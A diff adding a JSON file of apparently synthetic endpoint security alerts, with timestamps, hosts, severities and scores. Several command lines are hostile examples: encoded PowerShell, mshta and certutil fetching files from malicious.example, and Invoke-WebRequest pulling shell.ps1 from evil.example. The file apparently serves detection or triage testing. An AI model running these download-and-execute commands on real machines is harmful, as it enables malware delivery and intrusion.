@@ -1,0 +1,123 @@
+[
+    {
+      "timestamp": "2025-03-17T09:14:23Z",
+      "machine": "WS-0234",
+      "ip_address": "10.0.5.23",
+      "severity": "high",
+      "score": 8,
+      "process_name": "powershell.exe",
+      "command_line": "powershell.exe -enc SQBmACgA",
+      "description": "Encoded PowerShell command execution detected"
+    },
+    {
+      "timestamp": "2025-03-17T09:15:02Z",
+      "machine": "WS-0234",
+      "ip_address": "10.0.5.23",
+      "severity": "medium",
+      "score": 5,
+      "process_name": "winword.exe",
+      "command_line": "winword.exe invoice.docm",
+      "description": "Microsoft Word spawned a child process"
+    },
+    {
+      "timestamp": "2025-03-17T09:16:45Z",
+      "machine": "WS-0148",
+      "ip_address": "10.0.8.14",
+      "severity": "high",
+      "score": 9,
+      "process_name": "rundll32.exe",
+      "command_line": "rundll32.exe javascript.dll,RunHTMLApplication",
+      "description": "Suspicious rundll32 execution with scriptlet"
+    },
+    {
+      "timestamp": "2025-03-17T09:18:11Z",
+      "machine": "WS-0148",
+      "ip_address": "10.0.8.14",
+      "severity": "low",
+      "score": 2,
+      "process_name": "chrome.exe",
+      "command_line": "chrome.exe https://login.microsoftonline.com",
+      "description": "User initiated browser session"
+    },
+    {
+      "timestamp": "2025-03-17T09:20:36Z",
+      "machine": "WS-0311",
+      "ip_address": "10.0.12.31",
+      "severity": "medium",
+      "score": 6,
+      "process_name": "cmd.exe",
+      "command_line": "cmd.exe /c whoami",
+      "description": "Command shell executed by user"
+    },
+    {
+      "timestamp": "2025-03-17T09:22:08Z",
+      "machine": "WS-0311",
+      "ip_address": "10.0.12.31",
+      "severity": "high",
+      "score": 8,
+      "process_name": "wmic.exe",
+      "command_line": "wmic process list brief",
+      "description": "WMIC used for process enumeration"
+    },
+    {
+      "timestamp": "2025-03-17T09:24:51Z",
+      "machine": "WS-0197",
+      "ip_address": "10.0.3.97",
+      "severity": "medium",
+      "score": 5,
+      "process_name": "mshta.exe",
+      "command_line": "mshta.exe http://malicious.example/payload.hta",
+      "description": "MSHTA executed remote HTA file"
+    },
+    {
+      "timestamp": "2025-03-17T09:27:14Z",
+      "machine": "WS-0197",
+      "ip_address": "10.0.3.97",
+      "severity": "high",
+      "score": 9,
+      "process_name": "lsass.exe",
+      "command_line": "lsass.exe",
+      "description": "Suspicious access to LSASS process detected"
+    },
+    {
+      "timestamp": "2025-03-17T09:30:42Z",
+      "machine": "WS-0420",
+      "ip_address": "10.0.9.42",
+      "severity": "low",
+      "score": 1,
+      "process_name": "explorer.exe",
+      "command_line": "explorer.exe",
+      "description": "Normal user shell activity"
+    },
+    {
+      "timestamp": "2025-03-17T09:32:05Z",
+      "machine": "WS-0420",
+      "ip_address": "10.0.9.42",
+      "severity": "medium",
+      "score": 6,
+      "process_name": "certutil.exe",
+      "command_line": "certutil.exe -urlcache -split -f http://malicious.example/file.exe",
+      "description": "Certutil used to download remote file"
+    },
+    {
+      "timestamp": "2025-03-17T09:34:59Z",
+      "machine": "WS-0551",
+      "ip_address": "10.0.15.51",
+      "severity": "high",
+      "score": 9,
+      "process_name": "powershell.exe",
+      "command_line": "powershell.exe Invoke-WebRequest http://evil.example/shell.ps1",
+      "description": "PowerShell used to download remote script"
+    },
+    {
+      "timestamp": "2025-03-17T09:36:27Z",
+      "machine": "WS-0551",
+      "ip_address": "10.0.15.51",
+      "severity": "medium",
+      "score": 4,
+      "process_name": "taskmgr.exe",
+      "command_line": "taskmgr.exe",
+      "description": "Task Manager launched by user"
+    }
+  ]
+  
